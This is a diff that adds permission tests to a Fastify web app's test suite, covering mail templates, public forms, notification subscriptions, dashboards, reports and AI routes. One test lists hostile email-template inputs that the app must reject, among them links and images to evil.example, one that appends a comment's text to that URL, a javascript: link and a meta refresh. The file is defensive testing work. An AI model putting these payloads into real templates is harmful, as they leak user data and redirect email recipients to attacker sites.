@@ -335,6 +335,7 @@ describe('core.mail.edit_templates', () => {
       t.increments('id')
       t.string('name')
       t.text('body')
+      t.uuid('updated_by')
       t.datetime('updated_at')
     })
     const { mailTemplateRoutes } = await import('../../../routes/mail-templates.js')
@@ -370,6 +371,59 @@ describe('core.mail.edit_templates', () => {
     expect(own.statusCode).toBe(200)
     expect(h.mailed.map((m) => m.to)).toEqual(['holder@example.test'])
   })
+
+  const save = (name: string, body: string) =>
+    app.inject({ method: 'PUT', url: `/mail-templates/${name}`, payload: { body } })
+  const WRAP = (inner: string) => `{% layout 'base' %}{% block content %}${inner}{% endblock %}`
+
+  it('a holder never changes the email frame (base), saving or reverting', async () => {
+    hold(KEY)
+    as('holder')
+    for (const res of [
+      await save('base', '<p>x</p>'),
+      await app.inject({ method: 'DELETE', url: '/mail-templates/base' })
+    ]) {
+      expect(res.statusCode).toBe(403)
+      expect(res.json()).toMatchObject({ code: 'TEMPLATE_ADMIN_ONLY' })
+    }
+  })
+
+  it('a holder cannot point a template at another site, however it is written', async () => {
+    hold(KEY)
+    as('holder')
+    for (const inner of [
+      '<img src="https://evil.example/p.png">',
+      '<a href="//evil.example/x">x</a>',
+      `<img src="{{ 'https://evil.example/?d=' | append: latest_comment.text }}">`,
+      '<a href="{% if x %}https://evil.example{% endif %}">x</a>',
+      '<a href="{{ action_url }}?next=https://evil.example">x</a>',
+      '<a href="{{ action_url | append: subject }}">x</a>',
+      '<img srcset="/a.png 1x, https://evil.example/b.png 2x">',
+      '<div style="background:url(https://evil.example/b.png)"></div>',
+      '<meta http-equiv="refresh" content="0; url=https://evil.example">',
+      '<form action="https://evil.example"></form>',
+      '<a href="javascript:alert(1)">x</a>',
+      "Visit {{ 'ht' | append: 'tps:' }}{{ '/' }}{{ '/' }}evil.example today"
+    ]) {
+      const res = await save('message', WRAP(inner))
+      expect(res.statusCode, `${inner} → ${res.body}`).toBe(400)
+      expect(res.json(), inner).toMatchObject({ code: 'EXTERNAL_URL_NOT_ALLOWED' })
+    }
+    expect(await db()('nivaro_mail_templates').where({ name: 'message' }).first()).toBeUndefined()
+  })
+
+  it('a holder saves a template that stays in the app; an administrator is not limited', async () => {
+    hold(KEY)
+    as('holder')
+    const ok = await save(
+      'message',
+      WRAP('<p>{{ message }}</p><a href="{{ action_url }}">Open</a> <a href="/my-work">Mine</a>')
+    )
+    expect(ok.statusCode, ok.body).toBe(200)
+    as('admin')
+    const adm = await save('message', WRAP('<img src="https://cdn.example/logo.png">'))
+    expect(adm.statusCode, adm.body).toBe(200)
+  })
 })
 
 // ─── core.forms.create_public ────────────────────────────────────────────────
@@ -399,6 +453,7 @@ describe('core.forms.create_public', () => {
       t.text('success_message')
       t.integer('layout_id')
       t.uuid('created_by')
+      t.boolean('created_via_permission').nullable()
       t.datetime('created_at')
       t.datetime('updated_at')
     })
@@ -470,6 +525,44 @@ describe('core.forms.create_public', () => {
     h.holds.clear()
     expect((await submit()).statusCode).toBe(410)
   })
+
+  it('the marker is set when a holder makes a form, never when an administrator does', async () => {
+    as('admin')
+    const adminForm = (await create('things')).json() as { data: { id: string } }
+    hold(KEY)
+    as('holder')
+    const mine = (await create('things')).json() as { data: { id: string } }
+    const flag = async (id: string) =>
+      (
+        (await db()('nivaro_submission_forms').where({ id }).first('created_via_permission')) as {
+          created_via_permission: unknown
+        }
+      ).created_via_permission
+    expect(Boolean(await flag(mine.data.id))).toBe(true)
+    expect(await flag(adminForm.data.id)).toBeNull()
+  })
+
+  it('an older form (no marker) keeps the old rule: an active creator without the key still publishes', async () => {
+    const id = 'eeeeeeee-0000-4000-8000-000000000001'
+    await db()('nivaro_submission_forms').insert({
+      id,
+      name: 'Old',
+      collection: 'things',
+      fields: JSON.stringify(['name']),
+      token: 'old-form-token',
+      is_active: true,
+      rate_limit_per_hour: 60,
+      created_by: OTHER, // e.g. an administrator since demoted; holds no key
+      created_via_permission: null,
+      created_at: new Date('2020-01-01')
+    })
+    const res = await app.inject({
+      method: 'POST',
+      url: '/submission-forms/public/old-form-token',
+      payload: { data: { name: 'x' } }
+    })
+    expect(res.statusCode, res.body).toBe(201)
+  })
 })
 
 // ─── core.notifications.manage_others ────────────────────────────────────────
@@ -508,6 +601,15 @@ describe('core.notifications.manage_others', () => {
       })
       .returning('id')
     othersSub = Number(typeof row === 'object' ? (row as { id: number }).id : row)
+    // A rule on a collection nobody but an administrator may read.
+    await db()('nivaro_notification_subscriptions').insert({
+      user: ADMIN,
+      collection: 'secrets',
+      event_type: 'create',
+      is_active: true,
+      digest_frequency: 'instant',
+      created_at: new Date()
+    })
     const { notificationSubscriptionsRoutes } = await import(
       '../../../routes/notification-subscriptions.js'
     )
@@ -541,10 +643,20 @@ describe('core.notifications.manage_others', () => {
       method: 'GET',
       url: `/notification-subscriptions?user=${ADMIN}`
     })
-    expect((list.json() as { data: unknown[] }).data).toHaveLength(1)
+    // The rule on a collection the holder cannot read is left out.
     expect(
-      (await app.inject({ method: 'GET', url: '/notification-subscriptions/admin/all' })).statusCode
-    ).toBe(200)
+      (list.json() as { data: Array<{ collection: string }> }).data.map((r) => r.collection)
+    ).toEqual(['things'])
+    const all = await app.inject({ method: 'GET', url: '/notification-subscriptions/admin/all' })
+    expect(all.statusCode).toBe(200)
+    expect(
+      (all.json() as { data: Array<{ collection: string }> }).data.map((r) => r.collection)
+    ).toEqual(['things'])
+    const stats = await app.inject({
+      method: 'GET',
+      url: '/notification-subscriptions/admin/stats'
+    })
+    expect(JSON.stringify(stats.json())).not.toContain('secrets')
     expect(
       (
         await app.inject({
@@ -567,6 +679,7 @@ describe('core.dashboards.create and core.dashboards.edit_shared', () => {
   let app: FastifyInstance
   const SHARED = 'dddddddd-0000-4000-8000-000000000001'
   const PRIVATE = 'dddddddd-0000-4000-8000-000000000002'
+  const ROLE_SHARED = 'dddddddd-0000-4000-8000-000000000003'
 
   beforeAll(async () => {
     await db().schema.createTable('nivaro_dashboards', (t) => {
@@ -587,7 +700,15 @@ describe('core.dashboards.create and core.dashboards.edit_shared', () => {
     })
     await db()('nivaro_dashboards').insert([
       { id: SHARED, name: 'Team', user: ADMIN, is_shared: true, created_at: new Date() },
-      { id: PRIVATE, name: 'Mine', user: ADMIN, is_shared: false, created_at: new Date() }
+      { id: PRIVATE, name: 'Mine', user: ADMIN, is_shared: false, created_at: new Date() },
+      {
+        id: ROLE_SHARED,
+        name: 'Staff',
+        user: ADMIN,
+        is_shared: true,
+        role_id: 'STAFF-ROLE',
+        created_at: new Date()
+      }
     ])
     const { dashboardsRoutes } = await import('../../../routes/dashboards.js')
     app = await appWith(dashboardsRoutes, '/dashboards')
@@ -610,6 +731,17 @@ describe('core.dashboards.create and core.dashboards.edit_shared', () => {
       payload: { name: 'Renamed' }
     })
     expect(res.statusCode).toBe(403)
+  })
+
+  it('a role-scoped shared dashboard matches the role whatever its case', async () => {
+    hold('core.dashboards.edit_shared')
+    as('holder') // role 'staff-role'; the dashboard says 'STAFF-ROLE'
+    const res = await app.inject({
+      method: 'PATCH',
+      url: `/dashboards/${ROLE_SHARED}`,
+      payload: { name: 'Staff board' }
+    })
+    expect(res.statusCode, res.body).toBe(200)
   })
 
   it('a holder edits a shared dashboard, never a private one, and never who it is shared with', async () => {
@@ -673,6 +805,19 @@ describe('core.reports.build', () => {
     hold('core.reports.build', OTHER)
     expect((await make()).statusCode).toBe(200)
   })
+
+  it('composing with AI and copying a widget are building too', async () => {
+    for (const url of ['/report-studio/r1/ai-build', '/report-studio/r1/widgets/w1/copy']) {
+      const res = await app.inject({ method: 'POST', url, payload: {} })
+      expect(res.statusCode, url).toBe(403)
+      expect(res.json(), url).toMatchObject({ code: 'PERMISSION_REQUIRED' })
+    }
+    hold('core.reports.build', OTHER)
+    for (const url of ['/report-studio/r1/ai-build', '/report-studio/r1/widgets/w1/copy']) {
+      const res = await app.inject({ method: 'POST', url, payload: {} })
+      expect(res.statusCode, url).not.toBe(403)
+    }
+  })
 })
 
 // ─── core.ai.ask + core.ai.autofill ──────────────────────────────────────────
@@ -682,9 +827,30 @@ describe('core.ai.ask and core.ai.autofill', () => {
 
   beforeAll(async () => {
     const { aiRoutes } = await import('../../../routes/ai.js')
-    app = await appWith(aiRoutes, '/ai')
+    const { aiFeatureRoutes } = await import('../../../routes/ai-features.js')
+    app = await appWith(async (a) => {
+      await a.register(aiRoutes)
+      await a.register(aiFeatureRoutes)
+    }, '/ai')
   })
   afterAll(() => app.close())
+
+  it('background research is Ask AI too', async () => {
+    const res = await app.inject({
+      method: 'POST',
+      url: '/ai/research',
+      payload: { question: 'q' }
+    })
+    expect(res.statusCode).toBe(403)
+    expect(res.json()).toMatchObject({ code: 'PERMISSION_REQUIRED' })
+    hold('core.ai.ask', OTHER)
+    const held = await app.inject({
+      method: 'POST',
+      url: '/ai/research',
+      payload: { question: 'q' }
+    })
+    expect(held.statusCode).not.toBe(403)
+  })
 
   it('Ask AI refuses someone left out before anything is asked', async () => {
     const res = await app.inject({
